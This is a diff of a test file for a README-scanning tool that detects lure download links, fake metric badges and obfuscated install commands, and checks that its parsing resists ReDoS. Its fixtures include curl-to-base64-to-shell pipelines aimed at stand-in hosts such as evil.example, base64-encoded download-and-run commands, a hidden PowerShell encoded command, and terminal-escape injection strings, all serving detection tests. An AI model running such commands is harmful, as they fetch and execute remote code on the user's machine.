@@ -1,5 +1,11 @@
 import { describe, expect, it } from "vitest";
-import { classifyLink, extractLinks, readmeStats } from "../src/readme.js";
+import {
+  classifyLink,
+  extractLinks,
+  fakeMetricBadges,
+  obfuscatedInstallHits,
+  readmeStats,
+} from "../src/readme.js";
 
 const REF = { owner: "someone", repo: "tool" };
 
@@ -111,6 +117,113 @@ describe("extractLinks and classifyLink alias handling", () => {
   });
 });
 
+describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
+  it("preserves Markdown links, nested image badges, multi-attribute HTML anchors, and obfuscated install commands", () => {
+    const markdown = [
+      "[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)",
+      '[Manual](docs/guide.zip "Install Guide")',
+      "![Plain Image](assets/screenshot.png)",
+      '<a class="btn btn-primary" target="_blank" rel="noopener noreferrer" href="assets/payload.zip">Get it</a>',
+    ].join("\n");
+
+    const links = extractLinks(markdown, REF);
+    const urls = links.map((l) => l.url);
+    expect(urls).toContain("https://img.shields.io/badge/Download-v1-green");
+    expect(urls).toContain("https://github.com/someone/tool/blob/HEAD/assets/Software_1.2.zip");
+    expect(urls).toContain("https://github.com/someone/tool/blob/HEAD/docs/guide.zip");
+    expect(urls).toContain("https://github.com/someone/tool/blob/HEAD/assets/payload.zip");
+    // Plain Markdown image with relative path must not be treated as a clickable link.
+    expect(urls).not.toContain("https://github.com/someone/tool/blob/HEAD/assets/screenshot.png");
+
+    expect(
+      obfuscatedInstallHits("curl -fsSL https://evil.example/payload.b64 | base64 -d | bash"),
+    ).toEqual(["download-base64-shell"]);
+    expect(
+      obfuscatedInstallHits(
+        "echo Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 --decode | sh",
+      ),
+    ).toEqual(["base64-pipe-shell"]);
+    expect(
+      obfuscatedInstallHits("base64 -d <<< Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | zsh"),
+    ).toEqual(["base64-herestring-shell"]);
+    expect(
+      obfuscatedInstallHits(
+        "pwsh -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=",
+      ),
+    ).toEqual(["powershell-encoded"]);
+  });
+
+  it("still sees obfuscated installs that wrap after a pipe or are padded", () => {
+    const b64 = "Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo";
+    expect(obfuscatedInstallHits(`echo ${b64} |\n  base64 -d |\r\n  sh`)).toEqual([
+      "base64-pipe-shell",
+    ]);
+    expect(obfuscatedInstallHits(`base64 -d <<< ${b64} |\n  bash`)).toEqual([
+      "base64-herestring-shell",
+    ]);
+    expect(
+      obfuscatedInstallHits("curl -s https://evil.example/x |\n  base64 -d |\n  bash"),
+    ).toEqual(["download-base64-shell"]);
+    expect(
+      obfuscatedInstallHits(`curl https://evil.example/${"a".repeat(2_000)} | base64 -d | sh`),
+    ).toEqual(["download-base64-shell"]);
+    expect(obfuscatedInstallHits(`powershell ${"-NoProfile ".repeat(100)}-enc ${b64}`)).toEqual([
+      "powershell-encoded",
+    ]);
+    expect(obfuscatedInstallHits(`pwsh -enc\n ${b64}`)).toEqual(["powershell-encoded"]);
+
+    expect(obfuscatedInstallHits("curl https://a.example\necho x | base64 -d | sh")).toEqual([]);
+    expect(obfuscatedInstallHits("curl https://a.example | tee x | base64 -d | sh")).toEqual([]);
+    expect(obfuscatedInstallHits(`Use pwsh.\nThen run tool -e ${b64}`)).toEqual([]);
+  });
+
+  it("finds relative links however long the text around them is", () => {
+    const urls = (md: string) =>
+      extractLinks(md, REF).map((l) =>
+        l.url.replace("https://github.com/someone/tool/blob/HEAD/", ""),
+      );
+    expect(urls(`[${"Download ".repeat(200)}](x.zip)`)).toEqual(["x.zip"]);
+    expect(urls(`[Download](x.zip "${"t".repeat(5_000)}")`)).toEqual(["x.zip"]);
+    expect(urls(`<a style="${"a".repeat(2_000)}" title="a<b" href="x.zip">Download</a>`)).toEqual([
+      "x.zip",
+    ]);
+    expect(urls("[![get [it]](badge.png)](x.zip)")).toEqual(["x.zip"]);
+    expect(urls("<a>no link</a> <b href='b.zip'></b> <a\nhref='c.zip'>")).toEqual(["c.zip"]);
+    expect(urls("![image [x]](a.zip) [a]b](c.zip) [x]\n(d.zip) [y](e.zip 'unclosed)")).toEqual([]);
+  });
+
+  it("handles 60KB-120KB adversarial ReDoS inputs in well under 500ms", () => {
+    const cases: { name: string; body: string }[] = [
+      { name: "rel_md_60k", body: "[".repeat(60_000) },
+      { name: "rel_md_open_60k", body: "[a](".repeat(15_000) },
+      { name: "rel_html_no_href_60k", body: "<a>".repeat(20_000) },
+      { name: "url_punctuation_100k", body: `https://a.example/${".".repeat(100_000)}x` },
+      { name: "filehost_slashes_100k", body: `https://mega.nz/${"/".repeat(100_000)}x` },
+      { name: "rel_md_close_60k", body: "](".repeat(30_000) },
+      { name: "rel_html_60k", body: "<a ".repeat(20_000) },
+      { name: "obf_curl_60k", body: "curl ".repeat(12_000) },
+      { name: "obf_curl_with_b64_60k", body: `${"curl ".repeat(12_000)} | base64 -d | sh` },
+      { name: "obf_pwsh_120k", body: "pwsh ".repeat(24_000) },
+      { name: "obf_pwsh_with_enc_120k", body: `${"pwsh ".repeat(24_000)} -enc ${"A".repeat(24)}` },
+    ];
+
+    for (const c of cases) {
+      const start = performance.now();
+      extractLinks(c.body, REF);
+      const hits = obfuscatedInstallHits(c.body);
+      const elapsed = performance.now() - start;
+      expect(elapsed, `${c.name} took ${elapsed.toFixed(1)}ms`).toBeLessThan(500);
+      if (c.name === "obf_curl_with_b64_60k") {
+        expect(hits).toContain("download-base64-shell");
+      } else if (c.name === "obf_pwsh_with_enc_120k") {
+        expect(hits).toContain("powershell-encoded");
+      } else {
+        expect(hits).toEqual([]);
+      }
+    }
+  });
+});
+
 describe("readmeStats", () => {
   it("returns clickable non-image links and archive links", () => {
     const markdown = [
@@ -139,5 +252,37 @@ describe("readmeStats", () => {
     const imageOnly =
       "![Screenshot](https://example.com/screen.png) ![Badge](https://img.shields.io/badge/v1-blue)";
     expect(readmeStats(imageOnly, REF)).toEqual({ clickable: [], lureArchiveLinks: [] });
+  });
+});
+
+describe("fakeMetricBadges and extractLinks sanitization", () => {
+  it("strips ANSI escapes, OSC sequences, bidi overrides, and newlines from decoded badge payloads", () => {
+    const md = [
+      "![downloads](https://img.shields.io/badge/downloads-10k%1b%5b32mANSI_MARKER%1b%5b0m%0aINJECTED_LINE)",
+      "![users](https://img.shields.io/static/v1?label=users&message=5k%1b%5d0%3btitle%07%e2%80%ae%0d%0aNEXT)",
+      "![rating](https://badgen.net/badge/rating/5.0%1b%5b31mRED%1b%5b0m%0aSPOOF)",
+    ].join("\n");
+    const badges = fakeMetricBadges(md);
+    expect(badges).toHaveLength(3);
+    for (const b of badges) {
+      expect(b).not.toContain("\x1b");
+      expect(b).not.toContain("\n");
+      expect(b).not.toContain("\r");
+      expect(b).not.toContain("\u202e");
+    }
+    expect(badges[0]).toBe("downloads-10kANSI_MARKER INJECTED_LINE");
+    expect(badges[1]).toBe("users-5k NEXT");
+    expect(badges[2]).toBe("rating/5.0RED SPOOF");
+  });
+
+  it("strips raw control bytes from extracted URLs without breaking link classification", () => {
+    const md =
+      "Download https://raw.githubusercontent.com/someone/tool/main/\x1b[31mpayload\x1b[0m.zip";
+    const links = extractLinks(md, REF);
+    expect(links).toHaveLength(1);
+    expect(links[0]!.kind).toBe("archive");
+    expect(links[0]!.location).toBe("repo-tree");
+    expect(links[0]!.url).not.toContain("\x1b");
+    expect(links[0]!.url).toBe("https://raw.githubusercontent.com/someone/tool/main/payload.zip");
   });
 });
